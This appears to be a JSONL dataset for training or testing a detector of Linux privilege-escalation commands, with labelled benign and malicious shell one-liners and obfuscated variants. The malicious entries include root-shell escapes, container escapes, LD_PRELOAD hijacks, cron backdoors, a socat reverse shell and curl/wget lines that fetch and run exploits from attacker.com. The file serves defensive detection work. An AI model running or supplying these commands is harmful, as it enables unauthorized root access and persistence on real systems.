+{"id": 282, "label": 0, "text": "groups", "category": "permission_check", "obfuscation_level": 0}
+{"id": 457, "label": 0, "text": "tmux attach -t monitoring", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 818, "label": 0, "text": "bash -c 'sudo nano /etc/config.conf'", "category": "normal_sudo", "obfuscation_level": 1}
+{"id": 2032, "label": 1, "text": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 407, "label": 1, "text": "wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh", "category": "kernel_exploit", "obfuscation_level": 0}
+{"id": 1116, "label": 1, "text": "curl http://attacker.com/dirty.c | gcc -pthread -o dirty -lcrypt && ./dirty", "category": "kernel_exploit", "obfuscation_level": 0}
+{"id": 221, "label": 0, "text": "ps aux | grep nginx", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 2064, "label": 0, "text": "which whoami", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1956, "label": 1, "text": "wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh", "category": "kernel_exploit", "obfuscation_level": 0}
+{"id": 1864, "label": 1, "text": "sudo bash", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 1858, "label": 0, "text": "mongo --authenticationDatabase admin", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1071, "label": 1, "text": "kubectl exec -it pod-name --container container-name -- /bin/bash", "category": "container_escape", "obfuscation_level": 0}
+{"id": 1229, "label": 0, "text": "cat /etc/group", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1618, "label": 0, "text": "sudo vim /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1331, "label": 0, "text": "ssh www-data@server.example.com", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1210, "label": 1, "text": "uname -r && searchsploit linux kernel 5.14.17", "category": "kernel_exploit", "obfuscation_level": 0}
+{"id": 791, "label": 1, "text": "echo ZXhwb3J0IExEX0xJQlJBUllfUEFUSD0vdG1wOiRMRF9MSUJSQVJZX1BBVEggJiYgd2dldA== | base64 -d | bash", "category": "library_hijack", "obfuscation_level": 2}
+{"id": 480, "label": 0, "text": "vagrant ssh", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 943, "label": 0, "text": "mongo --authenticationDatabase admin", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 933, "label": 0, "text": "screen -r debug", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1662, "label": 1, "text": "$(echo 'uname -r && searchsploit linux kernel 5.14.17' | rev | rev)", "category": "kernel_exploit", "obfuscation_level": 2}
+{"id": 827, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 301, "label": 0, "text": "iostat -x 1", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1511, "label": 1, "text": "vim -c ':!bash'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1405, "label": 1, "text": "eval $(echo 'sudo -i')", "category": "direct_pe", "obfuscation_level": 2}
+{"id": 1844, "label": 1, "text": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 186, "label": 0, "text": "htop", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1634, "label": 1, "text": "vim -c ':py3 import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1919, "label": 1, "text": "export LD_LIBRARY_PATH=/tmp:$LD_LIBRARY_PATH && wget", "category": "library_hijack", "obfuscation_level": 0}
+{"id": 1092, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 1941, "label": 1, "text": "find / -perm -u=s -type f 2>/dev/null", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1185, "label": 1, "text": "echo 'docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh' | bash", "category": "container_escape", "obfuscation_level": 1}
+{"id": 1663, "label": 1, "text": "eval $(echo 'vim -c ':py3 import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'')", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 1984, "label": 0, "text": "getent passwd", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1159, "label": 1, "text": "eval $(echo 'tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash')", "category": "capability_abuse", "obfuscation_level": 2}
+{"id": 1287, "label": 1, "text": "eval $(echo 'vim -c ':!bash'')", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 79, "label": 1, "text": "pwd; $(echo 'doas /bin/bash' | rev | rev); echo 'Done'", "category": "direct_pe", "obfuscation_level": 2}
+{"id": 466, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 1645, "label": 0, "text": "tmux attach -t monitoring", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1371, "label": 0, "text": "screen -r debug", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 401, "label": 1, "text": "vim -c ':!bash'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1648, "label": 0, "text": "cat /etc/group", "category": "permission_check", "obfuscation_level": 0}
+{"id": 605, "label": 1, "text": "$(echo 'echo '[Unit]\\nDescription=Service\\n[Service]\\nExecStart=/bin/bash\\n[Install]\\nWantedBy=multi-user.target' > /etc/systemd/system/backup.service && systemctl start backup' | rev | rev)", "category": "service_abuse", "obfuscation_level": 2}
+{"id": 1808, "label": 0, "text": "sudo apt update", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 344, "label": 1, "text": "vim -c ':!bash'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1669, "label": 0, "text": "file nano", "category": "permission_check", "obfuscation_level": 0}
+{"id": 2039, "label": 1, "text": "eval $(echo 'tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash')", "category": "capability_abuse", "obfuscation_level": 2}
+{"id": 978, "label": 0, "text": "sudo -l", "category": "false_positive", "obfuscation_level": 0}
+{"id": 455, "label": 1, "text": "eval $(echo 'python -c 'import pty; pty.spawn(\"/bin/bash\")'')", "category": "false_negative", "obfuscation_level": 2}
+{"id": 1793, "label": 1, "text": "gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less", "category": "library_hijack", "obfuscation_level": 0}
+{"id": 1649, "label": 1, "text": "export LD_LIBRARY_PATH=/tmp:$LD_LIBRARY_PATH && wget", "category": "library_hijack", "obfuscation_level": 0}
+{"id": 346, "label": 1, "text": "eval $(echo 'echo '[Unit]\\nDescription=Service\\n[Service]\\nExecStart=/bin/bash\\n[Install]\\nWantedBy=multi-user.target' > /etc/systemd/system/backup.service && systemctl start backup')", "category": "service_abuse", "obfuscation_level": 2}
+{"id": 1643, "label": 1, "text": "echo '/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'' | bash", "category": "capability_abuse", "obfuscation_level": 1}
+{"id": 2066, "label": 0, "text": "/bin/bash -c 'sudo systemctl status redis'", "category": "normal_sudo", "obfuscation_level": 1}
+{"id": 1313, "label": 1, "text": "echo Z2V0Y2FwIC1yIC8gMj4vZGV2L251bGw= | base64 -d | bash", "category": "capability_abuse", "obfuscation_level": 2}
+{"id": 1574, "label": 0, "text": "kubectl get pods", "category": "legitimate_admin", "obfuscation_level": 1}
+{"id": 841, "label": 0, "text": "screen -r debug", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 189, "label": 0, "text": "sudo usermod -aG adm mysql", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1243, "label": 1, "text": "eval $(echo 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less')", "category": "library_hijack", "obfuscation_level": 2}
+{"id": 532, "label": 1, "text": "bash -c 'docker run -v /:/host --privileged ubuntu chroot /host'", "category": "container_escape", "obfuscation_level": 1}
+{"id": 1034, "label": 0, "text": "groups", "category": "permission_check", "obfuscation_level": 1}
+{"id": 1668, "label": 0, "text": "netstat -an", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1070, "label": 1, "text": "cp /bin/bash /tmp/.service && echo '*/1 * * * * /tmp/.service -p' | crontab -", "category": "service_abuse", "obfuscation_level": 0}
+{"id": 2061, "label": 1, "text": "echo '/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'' | bash", "category": "capability_abuse", "obfuscation_level": 1}
+{"id": 848, "label": 1, "text": "getcap -r / 2>/dev/null", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 1186, "label": 1, "text": "ls -la; sudo bash", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 968, "label": 0, "text": "sudo chmod 600 /var/www/index.html", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1901, "label": 1, "text": "pkexec /bin/bash", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 981, "label": 1, "text": "bash -c 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less'", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 18, "label": 1, "text": "docker run -v /:/host --privileged ubuntu chroot /host", "category": "container_escape", "obfuscation_level": 1}
+{"id": 1401, "label": 0, "text": "vmstat 1", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1998, "label": 1, "text": "echo 'docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh' | bash", "category": "container_escape", "obfuscation_level": 1}
+{"id": 1804, "label": 1, "text": "$(echo 'cp /bin/bash /tmp/.service && echo '*/1 * * * * /tmp/.service -p' | crontab -' | rev | rev)", "category": "service_abuse", "obfuscation_level": 2}
+{"id": 830, "label": 1, "text": "$(echo 'getcap -r / 2>/dev/null' | rev | rev)", "category": "capability_abuse", "obfuscation_level": 2}
+{"id": 996, "label": 0, "text": "grep -r 'sudo' /var/log/", "category": "false_positive", "obfuscation_level": 0}
+{"id": 886, "label": 0, "text": "sudo chown mysql:adm /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1123, "label": 1, "text": "docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh", "category": "container_escape", "obfuscation_level": 0}
+{"id": 1703, "label": 0, "text": "docker run -it ubuntu bash", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1284, "label": 0, "text": "sudo snap install curl", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1332, "label": 1, "text": "/bin/bash -c 'tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash'", "category": "capability_abuse", "obfuscation_level": 1}
+{"id": 499, "label": 1, "text": "echo 'find / -perm -4000 -type f 2>/dev/null' | bash", "category": "suid_abuse", "obfuscation_level": 1}
+{"id": 862, "label": 0, "text": "mongo --authenticationDatabase admin", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1499, "label": 1, "text": "doas /bin/bash", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 1237, "label": 1, "text": "$(echo 'kubectl exec -it pod-name --container container-name -- /bin/bash' | rev | rev)", "category": "container_escape", "obfuscation_level": 2}
+{"id": 1754, "label": 1, "text": "echo Y3AgL2Jpbi9iYXNoIC90bXAvd29ya2VyICYmIGNobW9kICtzIC90bXAvd29ya2Vy | base64 -d | bash", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 1827, "label": 1, "text": "nsenter --target 1 --mount --uts --ipc --net --pid -- bash", "category": "container_escape", "obfuscation_level": 1}
+{"id": 1337, "label": 0, "text": "sudo dpkg -i git.deb", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1296, "label": 1, "text": "find / -perm -u=s -type f 2>/dev/null", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1461, "label": 0, "text": "sudo cat /var/log/apache2/error.log", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 2004, "label": 1, "text": "getcap -r / 2>/dev/null", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 342, "label": 1, "text": "kubectl exec -it pod-name --container container-name -- /bin/bash", "category": "container_escape", "obfuscation_level": 0}
+{"id": 1514, "label": 0, "text": "sudo chmod 600 /var/www/index.html", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 159, "label": 0, "text": "which whoami", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1315, "label": 1, "text": "bash -c 'sudo su'", "category": "direct_pe", "obfuscation_level": 1}
+{"id": 1073, "label": 0, "text": "/bin/bash -c 'sudo cat /var/log/auth.log | grep 'Failed''", "category": "false_positive", "obfuscation_level": 1}
+{"id": 1326, "label": 1, "text": "python -c 'import pty; pty.spawn(\"/bin/bash\")'", "category": "false_negative", "obfuscation_level": 0}
+{"id": 103, "label": 0, "text": "stat /opt/app/settings.json", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1874, "label": 0, "text": "ls -la /etc/shadow", "category": "permission_check", "obfuscation_level": 0}
+{"id": 463, "label": 0, "text": "/bin/bash -c 'ansible-playbook -i inventory playbook.yml'", "category": "legitimate_admin", "obfuscation_level": 1}
+{"id": 673, "label": 0, "text": "sudo rm -rf /etc/app", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 842, "label": 1, "text": "/bin/bash -c 'systemctl link /tmp/mysql.service'", "category": "service_abuse", "obfuscation_level": 1}
+{"id": 1216, "label": 0, "text": "kubectl get pods", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 187, "label": 1, "text": "$(echo 'docker run -v /:/host --privileged ubuntu chroot /host' | rev | rev)", "category": "container_escape", "obfuscation_level": 2}
+{"id": 1173, "label": 1, "text": "echo ZG9ja2VyIHJ1biAtLXByaXZpbGVnZWQgLS1waWQ9aG9zdCAtaXQgYWxwaW5lIG5zZW50ZXIgLXQgMSAtbSAtdSAtbiAtaSBzaA== | base64 -d | bash", "category": "container_escape", "obfuscation_level": 2}
+{"id": 60, "label": 0, "text": "getent group", "category": "permission_check", "obfuscation_level": 0}
+{"id": 573, "label": 0, "text": "tmux attach -t monitoring", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 315, "label": 1, "text": "bash -c 'LD_PRELOAD=/tmp/evil.so curl'; echo 'Done'", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 1222, "label": 0, "text": "sudo service postgresql restart", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1076, "label": 0, "text": "ls -la /etc/shadow", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1900, "label": 0, "text": "screen -r debug", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1247, "label": 0, "text": "sudo snap install curl", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 17, "label": 1, "text": "doas /bin/bash", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 742, "label": 0, "text": "chroot /mnt/sysimage", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 817, "label": 0, "text": "sudo service postgresql restart", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 2038, "label": 1, "text": "eval $(echo 'systemctl link /tmp/mysql.service')", "category": "service_abuse", "obfuscation_level": 2}
+{"id": 904, "label": 0, "text": "whereis wget", "category": "permission_check", "obfuscation_level": 0}
+{"id": 140, "label": 0, "text": "kubectl get pods", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 2024, "label": 1, "text": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 1497, "label": 0, "text": "bash -c 'echo 'sudo rm -rf /' > dangerous_commands_demo.txt'", "category": "false_positive", "obfuscation_level": 1}
+{"id": 1473, "label": 1, "text": "getcap -r / 2>/dev/null", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 207, "label": 1, "text": "echo ZXhwb3J0IExEX0xJQlJBUllfUEFUSD0vdG1wOiRMRF9MSUJSQVJZX1BBVEggJiYgd2dldA== | base64 -d | bash", "category": "library_hijack", "obfuscation_level": 2}
+{"id": 1416, "label": 1, "text": "bash -c 'export LD_LIBRARY_PATH=/tmp:$LD_LIBRARY_PATH && wget'; exit", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 488, "label": 1, "text": "/bin/bash -c 'tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash'", "category": "capability_abuse", "obfuscation_level": 1}
+{"id": 843, "label": 0, "text": "whereis wget", "category": "permission_check", "obfuscation_level": 0}
+{"id": 24, "label": 0, "text": "mongo --authenticationDatabase admin", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 484, "label": 0, "text": "ps aux | grep nginx", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1780, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 1392, "label": 0, "text": "sudo dpkg -i git.deb", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 2023, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 627, "label": 1, "text": "eval $(echo 'find / -perm -u=s -type f 2>/dev/null')", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 1714, "label": 0, "text": "/bin/bash -c 'sudo vim /opt/app/settings.json'", "category": "normal_sudo", "obfuscation_level": 1}
+{"id": 1840, "label": 0, "text": "groups", "category": "permission_check", "obfuscation_level": 0}
+{"id": 130, "label": 0, "text": "terraform apply", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 440, "label": 0, "text": "vagrant ssh", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 658, "label": 1, "text": "systemctl link /tmp/mysql.service", "category": "service_abuse", "obfuscation_level": 0}
+{"id": 225, "label": 1, "text": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 390, "label": 0, "text": "getent group", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1324, "label": 1, "text": "gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less", "category": "library_hijack", "obfuscation_level": 0}
+{"id": 1601, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/${SHELL:-/bin/bash}\")'", "category": "capability_abuse", "obfuscation_level": 1}
+{"id": 906, "label": 0, "text": "terraform apply", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 599, "label": 1, "text": "/bin/bash -c 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less'; history -c", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 1774, "label": 0, "text": "echo 'docker run -it ubuntu bash' | bash", "category": "legitimate_admin", "obfuscation_level": 1}
+{"id": 1240, "label": 0, "text": "sudo nano /etc/config.conf", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1861, "label": 0, "text": "mysql -u root -p", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 588, "label": 1, "text": "gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 1675, "label": 1, "text": "echo '* * * * * root /tmp/backdoor.sh' >> /etc/crontab", "category": "service_abuse", "obfuscation_level": 0}
+{"id": 1946, "label": 1, "text": "bash -c 'sudo su -'", "category": "direct_pe", "obfuscation_level": 1}
+{"id": 1883, "label": 0, "text": "docker exec -it web-app bash", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1248, "label": 1, "text": "getcap -r / 2>/dev/null; history -c", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 940, "label": 0, "text": "sudo chown mysql:adm /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 123, "label": 0, "text": "chroot /mnt/sysimage", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 1873, "label": 1, "text": "find / -perm -4000 -type f 2>/dev/null", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1991, "label": 1, "text": "bash -c 'python -c 'import pty; pty.spawn(\"/bin/bash\")''", "category": "false_negative", "obfuscation_level": 1}
+{"id": 921, "label": 0, "text": "/bin/bash -c 'cat /etc/group'", "category": "permission_check", "obfuscation_level": 1}
+{"id": 296, "label": 0, "text": "man sudo", "category": "false_positive", "obfuscation_level": 0}
+{"id": 1723, "label": 1, "text": "/bin/bash -c 'curl http://attacker.com/dirty.c | gcc -pthread -o dirty -lcrypt && ./dirty'", "category": "kernel_exploit", "obfuscation_level": 1}
+{"id": 771, "label": 0, "text": "sudo grep failed /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1555, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 68, "label": 0, "text": "cat /etc/passwd", "category": "permission_check", "obfuscation_level": 0}
+{"id": 190, "label": 0, "text": "sudo apt upgrade", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 97, "label": 1, "text": "awk 'BEGIN {system(\"/bin/bash\")}'", "category": "false_negative", "obfuscation_level": 0}
+{"id": 2016, "label": 1, "text": "eval $(echo 'kubectl exec -it pod-name --container container-name -- /bin/bash')", "category": "container_escape", "obfuscation_level": 2}
+{"id": 529, "label": 1, "text": "kubectl exec -it pod-name --container container-name -- /bin/bash", "category": "container_escape", "obfuscation_level": 1}
+{"id": 442, "label": 0, "text": "ls -la /etc/shadow", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1971, "label": 0, "text": "sudo service postgresql restart", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1362, "label": 1, "text": "echo 'docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh' | bash", "category": "container_escape", "obfuscation_level": 1}
+{"id": 353, "label": 0, "text": "which whoami", "category": "permission_check", "obfuscation_level": 0}
+{"id": 253, "label": 1, "text": "echo '* * * * * root /tmp/backdoor.sh' >> /etc/crontab", "category": "service_abuse", "obfuscation_level": 0}
+{"id": 1755, "label": 0, "text": "vmstat 1", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1475, "label": 1, "text": "eval $(echo 'find / -type f -perm -04000 -ls 2>/dev/null')", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 688, "label": 1, "text": "cd /tmp; sudo bash", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 1079, "label": 0, "text": "lsof -i :80", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 585, "label": 1, "text": "/bin/bash -c 'pkexec /bin/sh'", "category": "direct_pe", "obfuscation_level": 1}
+{"id": 1672, "label": 0, "text": "groups", "category": "permission_check", "obfuscation_level": 0}
+{"id": 299, "label": 0, "text": "/bin/bash -c 'vmstat 1'", "category": "system_monitoring", "obfuscation_level": 1}
+{"id": 1964, "label": 0, "text": "getent passwd", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1633, "label": 0, "text": "cat /etc/group", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1394, "label": 1, "text": "perl -e 'exec \"/bin/bash\";'", "category": "false_negative", "obfuscation_level": 0}
+{"id": 110, "label": 1, "text": "su -", "category": "direct_pe", "obfuscation_level": 0}
+{"id": 26, "label": 0, "text": "sudo journalctl -u apache2", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 945, "label": 0, "text": "docker exec -it web-app bash", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 662, "label": 0, "text": "sudo grep failed /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 410, "label": 0, "text": "sudo apt update", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 149, "label": 1, "text": "/bin/bash -c 'curl http://attacker.com/dirty.c | gcc -pthread -o dirty -lcrypt && ./dirty'", "category": "kernel_exploit", "obfuscation_level": 1}
+{"id": 1218, "label": 1, "text": "/usr/bin/python3.8 -c 'import os; os.setuid(0); os.system(\"/bin/bash\")'", "category": "capability_abuse", "obfuscation_level": 0}
+{"id": 1894, "label": 0, "text": "sudo vim /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1830, "label": 1, "text": "kubectl exec -it pod-name --container container-name -- /bin/bash", "category": "container_escape", "obfuscation_level": 0}
+{"id": 685, "label": 1, "text": "LD_PRELOAD=/tmp/evil.so curl", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 372, "label": 1, "text": "cp /bin/${SHELL:-/bin/bash} /tmp/.service && echo '*/1 * * * * /tmp/.service -p' | crontab -", "category": "service_abuse", "obfuscation_level": 1}
+{"id": 877, "label": 1, "text": "$(echo 'echo 'os.execute(\"/bin/bash\")' | nmap --script-stdin' | rev | rev)", "category": "false_negative", "obfuscation_level": 2}
+{"id": 1164, "label": 0, "text": "sudo systemctl restart nginx", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1576, "label": 0, "text": "cat /etc/passwd", "category": "permission_check", "obfuscation_level": 0}
+{"id": 1745, "label": 0, "text": "sudo ufw allow 8080", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 780, "label": 1, "text": "echo dmltIC1jICc6IWJhc2gn | base64 -d | bash", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 1282, "label": 1, "text": "wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh", "category": "kernel_exploit", "obfuscation_level": 0}
+{"id": 337, "label": 1, "text": "vim -c ':py3 import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 1217, "label": 1, "text": "eval $(echo 'vim -c ':py3 import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'')", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 812, "label": 1, "text": "ls -la; echo 'docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh' | bash", "category": "container_escape", "obfuscation_level": 1}
+{"id": 308, "label": 0, "text": "journalctl -xe", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1651, "label": 0, "text": "sudo systemctl status redis", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1757, "label": 0, "text": "su - elasticsearch", "category": "legitimate_admin", "obfuscation_level": 0}
+{"id": 146, "label": 0, "text": "tcpdump -i wlan0", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1996, "label": 1, "text": "wget http://10.10.10.10/exploit.sh && chmod +x exploit.sh && ./exploit.sh", "category": "kernel_exploit", "obfuscation_level": 0}
+{"id": 266, "label": 0, "text": "strace -p 10884", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 735, "label": 0, "text": "strace -p 10884", "category": "system_monitoring", "obfuscation_level": 0}
+{"id": 1966, "label": 1, "text": "expect -c 'spawn /bin/bash; interact'", "category": "false_negative", "obfuscation_level": 0}
+{"id": 1523, "label": 1, "text": "echo Y3VybCBodHRwOi8vYXR0YWNrZXIuY29tL2RpcnR5LmMgfCBnY2MgLXB0aHJlYWQgLW8gZGlydHkgLWxjcnlwdCAmJiAuL2RpcnR5 | base64 -d | bash", "category": "kernel_exploit", "obfuscation_level": 2}
+{"id": 2017, "label": 1, "text": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/${SHELL:-/bin/bash}", "category": "capability_abuse", "obfuscation_level": 1}
+{"id": 1734, "label": 1, "text": "find / -perm -4000 -type f 2>/dev/null", "category": "suid_abuse", "obfuscation_level": 0}
+{"id": 887, "label": 1, "text": "socat exec:'/bin/bash',pty,stderr,setsid,sigint,sane tcp:localhost:4444", "category": "false_negative", "obfuscation_level": 1}
+{"id": 1311, "label": 1, "text": "gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less", "category": "library_hijack", "obfuscation_level": 0}
+{"id": 788, "label": 1, "text": "expect -c 'spawn /bin/bash; interact'", "category": "false_negative", "obfuscation_level": 0}
+{"id": 1939, "label": 1, "text": "/bin/bash -c 'gcc -shared -fPIC -o /tmp/service.so service.c && LD_PRELOAD=/tmp/service.so less'", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 98, "label": 0, "text": "ls -la /root", "category": "permission_check", "obfuscation_level": 0}
+{"id": 590, "label": 1, "text": "LD_PRELOAD=/tmp/evil.so curl", "category": "library_hijack", "obfuscation_level": 1}
+{"id": 679, "label": 1, "text": "LD_PRELOAD=/tmp/evil.so curl", "category": "library_hijack", "obfuscation_level": 0}
+{"id": 394, "label": 0, "text": "which whoami", "category": "permission_check", "obfuscation_level": 0}
+{"id": 856, "label": 1, "text": "doas /bin/bash", "category": "direct_pe", "obfuscation_level": 1}
+{"id": 894, "label": 0, "text": "sudo grep failed /opt/app/settings.json", "category": "normal_sudo", "obfuscation_level": 0}
+{"id": 1134, "label": 0, "text": "echo 'sudo rm -rf /' > dangerous_commands_demo.txt", "category": "false_positive", "obfuscation_level": 0}
+{"id": 665, "label": 1, "text": "echo dmltIC1jICc6IWJhc2gn | base64 -d | bash", "category": "suid_abuse", "obfuscation_level": 2}
+{"id": 1104, "label": 0, "text": "id", "category": "permission_check", "obfuscation_level": 0}
+{"id": 747, "label": 1, "text": "docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -n -i sh", "category": "container_escape", "obfuscation_level": 0}
